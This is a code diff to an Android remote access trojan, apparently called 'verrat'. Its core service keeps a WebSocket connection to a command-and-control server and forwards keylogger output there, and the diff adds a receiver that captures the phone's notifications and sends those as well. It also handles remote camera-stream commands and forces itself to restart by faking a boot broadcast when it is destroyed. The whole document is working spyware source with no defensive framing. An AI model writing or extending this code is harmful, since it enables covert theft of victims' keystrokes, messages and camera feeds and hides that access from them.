@@ -24,13 +24,12 @@ import org.json.JSONObject;
 /**
  * Core foreground service: maintains WebSocket connection to C2,
  * dispatches incoming commands to the appropriate module.
- * Also receives keylog broadcasts from KeyloggerService and forwards to C2.
+ * Receives keylog and notification broadcasts and forwards to C2.
  */
 public class RatService extends Service {
 
     private static final String TAG     = "RatService";
     private static final String CHAN_ID = "verrat_svc";
-    // 10-minute wake lock timeout — avoids ANR on API 29+
     private static final long   WAKE_LOCK_TIMEOUT_MS = 10 * 60 * 1000L;
 
     private PowerManager.WakeLock wakeLock;
@@ -50,8 +49,9 @@ public class RatService extends Service {
     private PhoneDataModule  phoneDataModule;
     private RootChecker      rootChecker;
 
-    // receives keylog events broadcast by KeyloggerService
+    // broadcast receivers
     private BroadcastReceiver keylogReceiver;
+    private BroadcastReceiver notifReceiver;
 
     @Override
     public void onCreate() {
@@ -61,6 +61,7 @@ public class RatService extends Service {
         startForeground(1, buildNotification());
         initModules();
         registerKeylogReceiver();
+        registerNotifReceiver();
         startConnectionLoop();
     }
 
@@ -107,10 +108,7 @@ public class RatService extends Service {
         rootChecker     = new RootChecker();
     }
 
-    /**
-     * Register a local broadcast receiver for keylog events emitted by
-     * KeyloggerService. Forwards each captured text entry to C2.
-     */
+    /** Forward keylog broadcasts from KeyloggerService to C2. */
     private void registerKeylogReceiver() {
         keylogReceiver = new BroadcastReceiver() {
             @Override
@@ -127,11 +125,37 @@ public class RatService extends Service {
                 }
             }
         };
-        IntentFilter filter = new IntentFilter(KeyloggerService.ACTION);
+        registerLocalReceiver(keylogReceiver,
+            new IntentFilter(KeyloggerService.ACTION));
+    }
+
+    /** Forward notification broadcasts from NotificationListenerService to C2. */
+    private void registerNotifReceiver() {
+        notifReceiver = new BroadcastReceiver() {
+            @Override
+            public void onReceive(Context context, Intent intent) {
+                try {
+                    String raw = intent.getStringExtra("data");
+                    if (raw == null || socket == null || !socket.isConnected()) return;
+                    JSONObject entry = new JSONObject(raw);
+                    JSONArray batch = new JSONArray();
+                    batch.put(entry);
+                    socket.emitData("notification", batch);
+                } catch (Exception e) {
+                    Log.e(TAG, "notifReceiver: " + e.getMessage());
+                }
+            }
+        };
+        registerLocalReceiver(notifReceiver,
+            new IntentFilter(com.verrat.client.modules.NotificationListenerService.ACTION));
+    }
+
+    /** Registers a receiver with the correct exported flag for the API level. */
+    private void registerLocalReceiver(BroadcastReceiver receiver, IntentFilter filter) {
         if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.TIRAMISU) {
-            registerReceiver(keylogReceiver, filter, Context.RECEIVER_NOT_EXPORTED);
+            registerReceiver(receiver, filter, Context.RECEIVER_NOT_EXPORTED);
         } else {
-            registerReceiver(keylogReceiver, filter);
+            registerReceiver(receiver, filter);
         }
     }
 
@@ -194,7 +218,8 @@ public class RatService extends Service {
                     cameraModule.startStream(args.optString("facing", "front"), socket);
                     break;
                 case "start_screen_stream":
-                    socket.emitData("notification", new org.json.JSONArray()
+                    // MediaProjection requires user-interaction token; notify C2 instead
+                    socket.emitData("notification", new JSONArray()
                         .put(new JSONObject()
                             .put("app", "verrat")
                             .put("title", "Screen stream")
@@ -240,15 +265,21 @@ public class RatService extends Service {
     @Override
     public void onDestroy() {
         running = false;
-        if (keylogReceiver != null) {
-            try { unregisterReceiver(keylogReceiver); } catch (Exception ignored) {}
-        }
+        safeUnregister(keylogReceiver);
+        safeUnregister(notifReceiver);
         if (socket != null) socket.disconnect();
         if (wakeLock != null && wakeLock.isHeld()) wakeLock.release();
+        // re-schedule via BootReceiver broadcast
         Intent restart = new Intent(this, BootReceiver.class);
         restart.setAction("android.intent.action.BOOT_COMPLETED");
         sendBroadcast(restart);
         super.onDestroy();
+    }
+
+    private void safeUnregister(BroadcastReceiver r) {
+        if (r != null) {
+            try { unregisterReceiver(r); } catch (Exception ignored) {}
+        }
     }
 
     @Override
